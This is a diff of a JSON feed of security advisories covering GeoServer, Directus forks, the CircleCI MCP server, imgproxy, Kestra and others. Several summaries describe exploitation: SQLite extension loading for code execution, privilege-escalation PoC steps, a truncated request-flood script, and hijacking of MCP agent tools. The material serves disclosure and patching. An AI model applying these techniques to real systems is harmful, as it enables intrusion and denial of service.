VRT driver](https://gdal.org/en/stable/user/security.html#gdal-vrt-driver)",
-      "link": "https://github.com/advisories/GHSA-5v3x-f56f-2xm8",
-      "published": "2026-12-09T22:50:01Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-120706"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00604,
-      "epss_percentile": 0.50564,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-120704",
-      "title": "GeoServer: Remote Code Execution via SQLite JDBC Extension Loading in GeoServer JDBC Security Configuration",
-      "summary": "GeoServer's JDBC user/group service, role service and authentication provider accepted an administrator supplied JDBC connection URL and DML/DDL property file paths without validation. Choosing the SQLite driver with the `enable_load_extension=true` connection parameter, together with a DML file containing `SELECT load_extension(...)`, loads a native library of the attacker's choice into the GeoServer process.\n\n### Impact\n\nAn administrator, or anyone with access to an administrator session, can execute arbitrary code as the user running GeoServer.\n\n* On Windows both the DML file and the extension library can be loaded from an SMB share (UNC path), so no files need to be staged on the server.\n* On other platforms the attacker must first place the DML file and library on the server file system.\n\n### Details\n\n`AbstractJDBCService.initializeDSFromConfig()` passed the configured driver class and connection URL directly to the connection pool. `checkORCreateJDBCPropertyFile()` accepted absolute paths for the DML and DDL property files, including UNC paths. The DML statements run when the service is used, for example when listing users.\n\n### Mitigation\n\nRestrict access to the GeoServer administration console and REST API to trusted administrators, and do not install JDBC drivers that are not required (such as SQLite) on the GeoServer classpath.\n\n### Resolution\n\nJDBC security services now accept only known drivers and connection parameters for each driver, and reject absolute DML/DDL file paths. Additional parameters can be allowed with the `GEOSERVER_JDBC_EXTRA_PARAMETERS` property.\n\n* GeoServer 2.27.7, 2.28.6, 3.0.2",
-      "link": "https://github.com/advisories/GHSA-wc3v-48j7-xf57",
-      "published": "2026-12-09T22:49:25Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-120704"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.01597,
-      "epss_percentile": 0.76819,
-      "stack_match": [
-        "windows"
-      ]
-    },
-    {
-      "id": "CVE-2026-120701",
-      "title": "GeoServer: Unauthenticated SSRF via WPS `gs:DownloadMap` (`wps-download` extension)",
-      "summary": "GeoServer's `wps-download` extension provides the `gs:DownloadMap` and `gs:DownloadAnimation` processes, used to build a composite map image from a list of layers. Layers can reference the local WMS, or a remote WMS server by giving the process a `Capabilities` URL. The `Capabilities` URL was fetched directly, with no restriction enforced.\n\n### Impact\n\nWith the `wps` and `wps-download` extensions installed, anyone who can access the WPS endpoint can issue outbound requests to any address reachable by GeoServer, including internal-only infrastructure that was never meant to be exposed.\n\nThis can be used to:\n\n* Scan the internal network to gain insight for further exploits\n* Access internal WMS services\n\n### Details\n\n`DownloadMapProcess.getServer()` fetched the caller supplied `Capabilities` URL without consulting URL Checks. The process is available to anonymous users unless WPS process security restricts it.\n\n### Mitigation\n\nUse the WPS process security settings to disable `gs:DownloadMap` and `gs:DownloadAnimation`, or restrict them to trusted roles:\n\n* [Setting access roles](https://docs.geoserver.org/3.0.x/en/user/services/wps/security/#setting-access-roles)\n\n### Resolution\n\nThe `Capabilities` URL is subject to URL Checks in GeoServer 2.27.7, 2.28.6 and 3.0.2.\n\nUse URL Checks to allow access to trusted WMS service locations:\n\n* [URL Checks](https://docs.geoserver.org/3.0.x/en/user/security/urlchecks/)",
-      "link": "https://github.com/advisories/GHSA-3x82-qq72-g4p3",
-      "published": "2026-12-09T22:47:14Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-120701"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00705,
-      "epss_percentile": 0.54963,
-      "stack_match": []
-    },
-    {
-      "id": "GHSA-7w35-v7pm-5hfg",
-      "title": "d9: Directus Has GraphQL Alias Amplification Denial of Service Due to Missing Query Cost/Complexity Limits",
-      "summary": "> Port of upstream [GHSA-ph52-67fq-75wj](https://github.com/advisories/GHSA-ph52-67fq-75wj) (CVE-2026-35441). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #476, released in `@wbce-d9/api` 12.7.3, `@wbce-d9/directus9` 12.0.25.\n\n### Summary\n\nDirectus' GraphQL endpoints (`/graphql` and `/graphql/system`) did not deduplicate resolver invocations within a single request. An authenticated user could exploit GraphQL aliasing to repeat an expensive relational query many times in a single request, forcing the server to execute a large number of independent complex database queries concurrently, multiplying database load linearly with the number of aliases. The existing token limit on GraphQL queries still permitted enough aliases for significant resource exhaustion, while the relational depth limit applied per alias without reducing the total number executed. Rate limiting is disabled by default, meaning no built-in throttle prevented this from causing CPU, memory, and I/O exhaustion that could degrade or crash the service. Any authenticated user, including those with minimal read-only permissions, could trigger this condition.\n\n### Fix\n\nA request-scoped resolver deduplication mechanism was introduced and applied broadly across all GraphQL read resolvers, both system and items endpoints. When multiple aliases in a single request invoke the same resolver with identical arguments, only the first call executes; all subsequent aliases share its result. This eliminates the amplification factor regardless of how many aliases a query contains.\n\n### Impact\n\n- **Service degradation or outage:** Concurrent complex database queries exhaust the connection pool and server resources, affecting all users\n- **Low privilege required:** Any authenticated user, including those with read-only access to a single collection, can trigger this condition\n- **Linear scaling:** Impact scales with the number of aliases and depth of relational queries\n- **Compounded by concurrency:** ",
-      "link": "https://github.com/advisories/GHSA-7w35-v7pm-5hfg",
-      "published": "2026-12-09T22:46:11Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-35441"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00402,
-      "epss_percentile": 0.36534,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-95856",
-      "title": "CircleCI MCP Server: Unauthenticated command injection in run_evaluation_tests leads to RCE in the CircleCI runner",
-      "summary": "### Summary\nThe run_evaluation_tests tool builds a CircleCI pipeline configuration from caller-supplied input and submits it to the CircleCI API for execution. The promptFiles[].fileName parameter is declared as an unconstrained string and is interpolated, unquoted, into shell commands inside that configuration. A caller who controls fileName can inject arbitrary shell that runs in the CircleCI job, under the server's CircleCI token. In the documented \"Shared token (interim)\" remote deployment mode, the server requires no authentication, so the caller can be an unauthenticated network client.\n\n### Impact\nRemote command execution in the CircleCI runner of the configured account, reachable over the network with no credentials in the documented shared-token deployment. The injected shell runs with the server's CircleCI token ($CIRCLE_TOKEN) and every context/environment secret bound to the pipeline. Leaking that token hands an attacker the project's full CI/CD control surface (trigger pipelines, rerun workflows, roll back production). The same sink is reachable by any caller of the tool under stdio transport or per-user-token remote mode.\n\n### Patches\nFixed in [PR #169](https://github.com/CircleCI-Public/mcp-server-circleci/pull/169), merged commit [a06e26c](https://github.com/CircleCI-Public/mcp-server-circleci/commit/a06e26c09f1c77a72f38f3a97aeaa20fa26ef8c3):\n\n- Schema allowlist (inputSchema.ts): fileName must now match /^[A-Za-z0-9._-]+$/, rejecting shell metacharacters and path traversal before the handler runs.\n- Defense-in-depth quoting (handler.ts): fileName is single-quoted at both interpolation sites in the generated config.\n- Secure-by-default auth (extractToken.ts): isRequestTokenRequired() now returns true unless REQUIRE_REQUEST_TOKEN=false is set explicitly. Only affects the remote HTTP transport; stdio is unchanged.\n- README updated to document the REQUIRE_REQUEST_TOKEN=false opt-out for shared-token mode, with a security note.\n\n**Breaking change**: exist",
-      "link": "https://github.com/advisories/GHSA-m9x7-h9px-p447",
-      "published": "2026-12-09T22:41:41Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-95856"
+        "CVE-2026-85722"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -745,197 +712,24 @@
       "is_priority_product": false,
       "epss": null,
       "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-95855",
-      "title": "CircleCI MCP Server: DNS rebinding allows invocation of MCP tools using the server-held PAT",
-      "summary": "### Summary\nThe local MCP server did not validate the Host/Origin headers on incoming requests. A malicious webpage could use a DNS rebinding attack to bypass the browser-to-localhost boundary and reach a user's local MCP server endpoint, invoking MCP tools using the server-held Personal Access Token (PAT) without the user's knowledge or consent.\n\n### Impact\nAn attacker could invoke any MCP tool exposed by the local server, including pipeline execution, workflow reruns, and rollbacks, under the identity and permissions of the victim's CircleCI PAT, without direct network access to the victim's machine beyond getting them to visit a webpage.\n\n### Patches\nFixed in [PR #171](https://github.com/CircleCI-Public/mcp-server-circleci/pull/171) (merged June 29, commit e10e4a8), which added Host/Origin header validation, new environment variables (MCP_ALLOWED_HOSTS, MCP_ALLOWED_ORIGINS, MCP_BIND_HOST), and loopback restrictions.\n\n### Workarounds\nSet REQUIRE_REQUEST_TOKEN=true and restrict MCP_ALLOWED_HOSTS/MCP_ALLOWED_ORIGINS if unable to upgrade immediately.\n\n### References\nReported by Avishai Gonen, Pluto Security.",
-      "link": "https://github.com/advisories/GHSA-jwj7-74jh-p5c4",
-      "published": "2026-12-09T22:41:15Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-95855"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-95854",
-      "title": "CircleCI MCP Server: Missing destructiveHint annotations on destructive MCP tools",
-      "summary": "### Summary\nThe MCP tools run_pipeline, rerun_workflow, and run_rollback_pipeline were not annotated with destructiveHint, meaning MCP clients and hosts had no machine-readable signal that invoking these tools could trigger irreversible or high-impact actions (e.g., re-running or rolling back a CI pipeline). Without this annotation, a client could invoke these tools without the confirmation or elevated-risk handling that host applications typically apply to destructive operations.\n\n### Impact\nAn MCP client or host that relies on tool annotations to gate user confirmation for destructive actions could allow these three tools to run without an appropriate warning, potentially triggering unintended pipeline reruns or rollbacks.\n\n### Patches\nAnnotations were added to run_pipeline, rerun_workflow, and run_rollback_pipeline marking them as destructive. See commit [394581e](https://github.com/CircleCI-Public/mcp-server-circleci/commit/394581e2443c6d74a313027e0c0448d743b7273d). Deployed in npm version [0.18.0](https://www.npmjs.com/package/@circleci/mcp-server-circleci/v/0.18.0)\n\n### Workarounds\nNone; upgrade to the patched version.\n\n### Credits\nreported by Volodymyr Shkarban, with co-author Oleksandr Leontiev.",
-      "link": "https://github.com/advisories/GHSA-8xjg-jpfh-5257",
-      "published": "2026-12-09T22:25:44Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-95854"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "GHSA-q27g-6v5j-m8v3",
-      "title": "d9: Directus's S3 assets become unavailable after a burst of malformed transformations",
-      "summary": "> Port of upstream [GHSA-j8xj-7jff-46mx](https://github.com/advisories/GHSA-j8xj-7jff-46mx) (CVE-2025-30225). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #475, released in `@wbce-d9/api` 12.7.3, `@wbce-d9/storage-driver-s3` 10.0.6, `@wbce-d9/directus9` 12.0.25.\n\n### Summary\nWhen making many malformed transformation requests at once, at some point, all assets are being served as 403.\n\n### Details\nWhen I was investigating this issue, I have found that after a burst of malformed asset transformation requests, the amount of `sockets` held on [Agent on NodeHttpHandler](https://github.com/smithy-lang/smithy-typescript/blob/main/packages/node-http-handler/src/node-http-handler.ts#L189) was always equal to [`STORAGE_CLOUD_MAX_SOCKETS`](https://github.com/directus/directus/blob/main/packages/storage-driver-s3/src/index.ts#L89) making it impossible to have new connections causing assets to be inaccessible.\n\nAfter looking into this [issue on AWS SDK](https://github.com/aws/aws-sdk-js-v3/issues/6691) I found that if the [stream is requested](https://github.com/directus/directus/blob/main/api/src/services/assets.ts#L213), it needs to be consumed otherwise will hang forever. And as can be [seen here](https://github.com/directus/directus/blob/main/api/src/services/assets.ts#L184) the stream is not consumed, because `sharp` will throw an error on the invalid arguments. For example `?height=xyz`\n\nThe [timeouts set here](https://github.com/directus/directus/blob/main/packages/storage-driver-s3/src/index.ts#L87-L88)  had no noticeable effect on tests made.\n\n### PoC\nThis can be easily reproduced with the following steps:\n- setup AWS S3 storage\n- set STORAGE_CLOUD_MAX_SOCKETS: \"50\" (this value is lower than default for easier reproduction)\n- upload a file to your project\n- run this file (Replace the the file ID with the one you just uploaded):\n```ts\nimport axios from \"axios\";\n\nasync function start() {\n  Array.from({ length: 400 }, (_, i) => {\n    axios\n      .get(\n  ",
-      "link": "https://github.com/advisories/GHSA-q27g-6v5j-m8v3",
-      "published": "2026-12-09T22:23:37Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2025-30225"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.0044,
-      "epss_percentile": 0.40054,
-      "stack_match": [
-        "aws"
-      ]
-    },
-    {
-      "id": "GHSA-hf4r-j8mx-g7pj",
-      "title": "d9: Directus's S3 assets become unavailable after a burst of HEAD requests",
-      "summary": "> Port of upstream [GHSA-rv78-qqrq-73m5](https://github.com/advisories/GHSA-rv78-qqrq-73m5) (CVE-2025-30350). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #475, released in `@wbce-d9/api` 12.7.3, `@wbce-d9/storage-driver-s3` 10.0.6, `@wbce-d9/directus9` 12.0.25.\n\n### Summary\nThere's some tools that use Directus to sync content and assets.\nSome of those tools use HEAD method, like Shopify, to check the existence of files.\nAlthough, when making many HEAD requests at once, at some point, all assets are being served as 403.\n\n### Details\nWhen I was investigating this issue, I have found that after the burst of HEAD requests, the amount of `sockets` held on [Agent on NodeHttpHandler](https://github.com/smithy-lang/smithy-typescript/blob/main/packages/node-http-handler/src/node-http-handler.ts#L189) was always equal to [`STORAGE_CLOUD_MAX_SOCKETS`](https://github.com/directus/directus/blob/main/packages/storage-driver-s3/src/index.ts#L89) making it impossible to have new connections causing assets to be inaccessible.\n\nAfter looking into this [issue on AWS SDK](https://github.com/aws/aws-sdk-js-v3/issues/6691) I found that if the [stream is requested](https://github.com/directus/directus/blob/main/api/src/services/assets.ts#L213), it needs to be consumed otherwise will hang forever. And as can be [seen here](https://github.com/directus/directus/blob/main/api/src/controllers/assets.ts#L233-L238) the stream is not consumed.\n\nThe [timeouts set here](https://github.com/directus/directus/blob/main/packages/storage-driver-s3/src/index.ts#L87-L88)  had no noticeable effect on tests made.\n\n### PoC\nThis can be easily reproduced with the following steps:\n- setup AWS S3 storage\n- set STORAGE_CLOUD_MAX_SOCKETS: \"50\" (this value is lower than default for easier reproduction)\n- upload a file to your project\n- run this file (Replace the the file ID with the one you just uploaded):\n```ts\nimport axios from \"axios\";\n\nasync function start() {\n  Array.from({ length: 400 }, (",
-      "link": "https://github.com/advisories/GHSA-hf4r-j8mx-g7pj",
-      "published": "2026-12-09T22:22:59Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2025-30350"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.0044,
-      "epss_percentile": 0.40054,
-      "stack_match": [
-        "aws"
-      ]
-    },
-    {
-      "id": "GHSA-mpqv-hhgh-5rvm",
-      "title": "d9: Directus allows privilege escalation using Share feature",
-      "summary": "> Port of upstream [GHSA-pmf4-v838-29hg](https://github.com/advisories/GHSA-pmf4-v838-29hg) (CVE-2025-24353). d9 inherits the vulnerable code from Directus 9. Fixed in d9 by #443, released in `@wbce-d9/app` 11.2.1.\n\n### Summary\nWhen sharing an item, user can specify an arbitrary role. It allows user to use a higher-privileged role to see fields that otherwise the user should not be able to see.\n\n### Details\nSpecifying `role` on share should be available only for admins. The current flow has a security flaw.\n\nEach other role should allow to share only in the context of the same role. As there is no role hierarchy in Directus, it is impossible to tell which role is _higher_ or _lower_, so only admins should be able to specify the role for share.\n\nOptionally, instead of specifying a role, shareer* should be able to specify which fields (limited to fields shareer sees) are available on shared item. Similarily to import.\n\n*_shareer_ - a person that creates a share link to item\n\n### PoC\n1. Create a collection with a secret field. \n2. Create role A that sees the secret field\n3. Create role B that does not see the secret field, but can use share feature.\n4. Create item with secret field filled. \n5. Use account with role B to share the object as role A and gain unauthorized access to secret value.\n\nHere's video example: https://www.youtube.com/watch?v=DbV4IxbWzN4\nI had to upload it to YouTube, because GitHub allows only 10MB videos.\n\n### Impact\nImpacted are instances that use the share feature and have specific roles hierarchy and fields that are not visible for certain roles.",
-      "link": "https://github.com/advisories/GHSA-mpqv-hhgh-5rvm",
-      "published": "2026-12-09T22:21:28Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2025-24353"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00418,
-      "epss_percentile": 0.38175,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-113777",
-      "title": "Saulx Utils: Prototype pollution possible in deepMerge and deepMergeArrays",
-      "summary": "# Vulnerability Disclosure Report (Server-Side Prototype Pollution)\n---\n\n## Title\n\nServer-Side Prototype Pollution in `@saulx/utils@6.7.2` via `deepMerge()` and `deepMergeArrays()`\n\n---\n\n## Summary\n\n`@saulx/utils` versions `<= 6.7.2` are vulnerable to server-side prototype pollution (CWE-1321) in the\n`deepMergeArrays()` and `deepMerge()` functions within node.js environments. When either function processes an object\nderived from untrusted input via `JSON.pares()`, a `__proto__` key is recursively\nassigned onto `Object.prototype`, polluting the prototype of all objects in the running\nprocess. Depending on the consuming application, this can lead to denial of service, bypass\nof security logic that relies on default object properties, and where a gadget\nexists downstream, potentially remote code execution.\n\n---\n\n## Affected component\n\n- **Package:** `@saulx/utils` (npm)\n- **Affected versions:** `<= 6.7.2`\n- **Fixed version:** 6.7.3\n- **Affected functions:** `deepMerge`, `deepMergeArrays`\n- **Introduced in:** `https://github.com/atelier-saulx/utils/commit/546aa01d9f5d5f448968f11833f8642d3121ac28`\n- **Github Repo:** `https://github.com/atelier-saulx/utils`\n- **Npm Repo:** `https://www.npmjs.com/package/@saulx/utils/v/6.7.2`\n- **Weekly downloads:** ~8,200 at the time of writing this report\n\n---\n\n## Vulnerability details\n\n### Root-cause assessment\n\n- `deepMergeArrays()` and `deepMerge()` located in `/utils/dist/src/deepMerge.js` implement separate\n  merge logic in helper functions `merge()` and `mergeExcludeArray()` respectively; each is independently\n  fixable and one could be patched without addressing the other. The helper functions perform a recursive merge of \n  parameterized objects and do not filter for dangerous keys before merging properties from the source object into the \n  target object. When attacker controlled input is passed via `JSON.parse()`, this allows for the prototype chain to be \n  walked, and consequently, the `Object.prototype` to be polluted which ",
-      "link": "https://github.com/advisories/GHSA-h939-v5pf-p5xq",
-      "published": "2026-12-09T22:21:07Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-113777"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00509,
-      "epss_percentile": 0.45125,
       "stack_match": [
         "node.js"
       ]
     },
     {
-      "id": "https://security.paloaltonetworks.com/CVE-2026-0333",
-      "title": "CVE-2026-0333 Idira Secrets Manager: Man-in-the-Middle Code Execution on Windows (Severity: MEDIUM)",
-      "summary": "",
-      "link": "https://security.paloaltonetworks.com/CVE-2026-0333",
-      "published": "2026-12-09T22:20:00+00:00",
-      "source": "Palo Alto Security Advisories",
+      "id": "CVE-2026-85276",
+      "title": "Braintrust: LiteLLM instrumentation may record provider credentials in Braintrust trace metadata",
+      "summary": "### Impact\n\nAn implementation bug in Braintrust-maintained LiteLLM instrumentation caused most keyword arguments passed directly to instrumented LiteLLM calls to be included in Braintrust span metadata.\n\nThis could include provider credentials and cloud secrets such as:\n\n- `api_key`\n- authorization and API-key headers\n- Azure authentication tokens\n- AWS access keys, secret keys, and session tokens\n- Google Vertex AI credentials\n- other provider-specific credential arguments\n\nThis was not the result of a supply chain attack or a compromise of the `braintrust` PyPI package, build, publishing process, LiteLLM, or Braintrust systems.\n\nWhen affected traces were sent to Braintrust, these values were transmitted and stored in customer traces. Users with access to the affected Braintrust project and traces may have been able to view them.\n\nThe affected behavior was present when `wrap_litellm()` was first released in `braintrust` version `0.2.0` on July 25, 2025.\n\nA deployment may be affected when all of the following are true:\n\n1. It uses the `braintrust` Python package within: `>=0.2.0, <0.28.0`.\n2. It instruments LiteLLM through one of the following:\n   - `wrap_litellm()`, available beginning in `braintrust==0.2.0`;\n   - `patch_litellm()`, available beginning in `braintrust==0.3.5`; or\n   - `braintrust.auto_instrument()`, available beginning in `braintrust==0.5.2`.\n3. It passes credentials directly as keyword arguments to an instrumented LiteLLM call.\n\nFor example:\n\n```python\nlitellm.completion(\n    model=\"gpt-4o-mini\",\n    messages=[{\"role\": \"user\", \"content\": \"Hello\"}],\n    api_key=\"...\",\n)\n```\n\nOther potentially affected forms include:\n\n```python\nlitellm.completion(\n    model=\"azure/example\",\n    messages=[...],\n    azure_ad_token=\"...\",\n)\n```\n\n```python\nlitellm.completion(\n    model=\"bedrock/example\",\n    messages=[...],\n    aws_access_key_id=\"...\",\n    aws_secret_access_key=\"...\",\n    aws_session_token=\"...\",\n)\n```\n\n```python\nlitellm.completion(\n    model=\"vertex_ai/",
+      "link": "https://github.com/advisories/GHSA-xwg7-7579-vg67",
+      "published": "2026-12-11T00:36:09Z",
+      "source": "GitHub Security Advisories",
       "tags": [
-        "network",
-        "paloalto",
-        "psirt",
-        "advisory"
+        "github",
+        "advisories",
+        "oss"
       ],
       "cve_ids": [
-        "CVE-2026-0333"
+        "CVE-2026-85276"
       ],
       "in_kev": false,
       "kev_date_added": null,
@@ -949,359 +743,16 @@
       "epss": null,
       "epss_percentile": null,
       "stack_match": [
-        "windows"
-      ]
-    },
-    {
-      "id": "https://security.paloaltonetworks.com/CVE-2026-0340",
-      "title": "CVE-2026-0340 Idira PAM Self-Hosted: Authenticated Remote Code Execution (Severity: MEDIUM)",
-      "summary": "",
-      "link": "https://security.paloaltonetworks.com/CVE-2026-0340",
-      "published": "2026-12-09T22:20:00+00:00",
-      "source": "Palo Alto Security Advisories",
-      "tags": [
-        "network",
-        "paloalto",
-        "psirt",
-        "advisory"
-      ],
-      "cve_ids": [
-        "CVE-2026-0340"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "https://security.paloaltonetworks.com/CVE-2026-0341",
-      "title": "CVE-2026-0341 Idira Secrets Manager: Improper Check for Unusual or Exceptional Conditions Vulnerability (Severity: MEDIUM)",
-      "summary": "",
-      "link": "https://security.paloaltonetworks.com/CVE-2026-0341",
-      "published": "2026-12-09T22:20:00+00:00",
-      "source": "Palo Alto Security Advisories",
-      "tags": [
-        "network",
-        "paloalto",
-        "psirt",
-        "advisory"
-      ],
-      "cve_ids": [
-        "CVE-2026-0341"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-115581",
-      "title": "imgproxy: custom BMP loader heap buffer overflow causes remote process crash",
-      "summary": "The decoder accepts arbitrary BMP bit depths for uncompressed `BI_RGB` input, routes every value greater than or equal to 24 through its 24/32-bit row generator, allocates a row buffer sized for at most four bytes per pixel, and then reads a row sized from the attacker-controlled bit depth. The inconsistent allocation and read invariants allow source-image bytes to be written beyond the native heap allocation.\n\nThere is a memory-safety defect by compiling the exact v4.0.11 loader with AddressSanitizer. At width 512, a valid 32-bpp BMP uses a 2,052-byte row buffer, reads 2,048 bytes, and completes normally. A matched 40-bpp input retains the same 2,052-byte allocation but performs a 2,560-byte write. ASan reports a 508-byte heap-buffer-overflow at the first byte after the allocation.\n\nThe terminal availability impact was reproduced using the immutable official v4.0.11 container image and its documented HTTP processing route. One request for a crafted 65535-bpp BMP caused a fatal `SIGSEGV` in `runtime.memmove`, with the stack continuing through `AsyncBuffer.ReadAt` and `vips.imgproxyReaderRead`. The entire imgproxy process exited with status 2; both `/health` and processing of a safe image became unavailable. Restarting the same container restored normal processing. No live or third-party system was tested.\n\nThe overwrite bytes and length are attacker controlled. Two bounded, non-weaponized canonical-marker experiments against the unmodified official image did not demonstrate attacker control of a crash program counter or reliable code execution, so I do not claim RCE. The confirmed impact is an unauthenticated remote process crash and complete loss of service until restart.\n\n## Vulnerability Details\n\n### Remote source-to-sink path\n\nThe exact v4.0.11 source establishes the following path:\n\n1. [`vips/bmpload.c`](https://github.com/imgproxy/imgproxy/blob/e23fa8b71ad208c1c2ab938e2249fc55241dd61d/vips/bmpload.c#L175-L245)\n   reads the 16-bit `bpp` field from the attacker-",
-      "link": "https://github.com/advisories/GHSA-55vq-g34m-xp8f",
-      "published": "2026-12-09T22:06:33Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-115581"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": 0.00725,
-      "epss_percentile": 0.55706,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-123350",
-      "title": "Kestra permits execution of soft-deleted flows",
-      "summary": "### Summary\n\nDeleting a flow in Kestra (`DELETE /api/v1/{tenant}/flows/{namespace}/{id}`) is a **soft delete**: it writes a new flow revision with `deleted = true`. After deletion the flow disappears from the UI, from flow listings/search, and from `GET .../flows/{namespace}/{id}` (which returns `404`).\n\nHowever, the execution-creation path resolves the flow through `FlowService.getFlowIfExecutableOrThrow` \u2192 `FlowRepositoryInterface.findByIdWithoutAcl`, and that repository method **hard-codes `allowDeleted = true`**. The \"latest revision\" it returns is therefore the deleted one, and `getFlowIfExecutableOrThrow` - which rejects *disabled* and *invalid* flows but has **no check for the deleted state** - returns it, and the flow is executed normally.\n\nConsequently, a flow an operator has deleted **remains fully executable** via the execution API: its tasks run, its logic executes, and it continues to read secrets and produce outputs (demonstrated live below returning the secret value after deletion). Deletion - which operators reasonably treat as a way to *revoke* a flow (a flow referencing a secret that must no longer be used, or a flow with a dangerous script that must be retired) - does not actually stop the flow from running.\n\n### Details\n\nCompare the two repository resolvers - `findById` honours the caller's flag, but the execution path's `findByIdWithoutAcl` hard-codes `true`:\n\n`jdbc/src/main/java/io/kestra/jdbc/repository/AbstractJdbcFlowRepository.java` (\u2248163, 185, 193)\n```java\n// findById(...) - honours caller flag (default false -> excludes deleted)\n.where(this.defaultFilter(tenantId, Boolean.TRUE.equals(allowDeleted)))\n\n// findByIdWithoutAcl(...) - hard-codes true -> INCLUDES deleted\n.where(this.defaultFilterWithNoACL(tenantId, true))\n```\n\n`jdbc/src/main/java/io/kestra/jdbc/repository/AbstractJdbcRepository.java:56-68`\n```java\n// allowDeleted == true  -> DELETED_FIELD.in(true, false)   (includes deleted rows)\n// allowDeleted == false -> DELETED_FIELD.eq(fals",
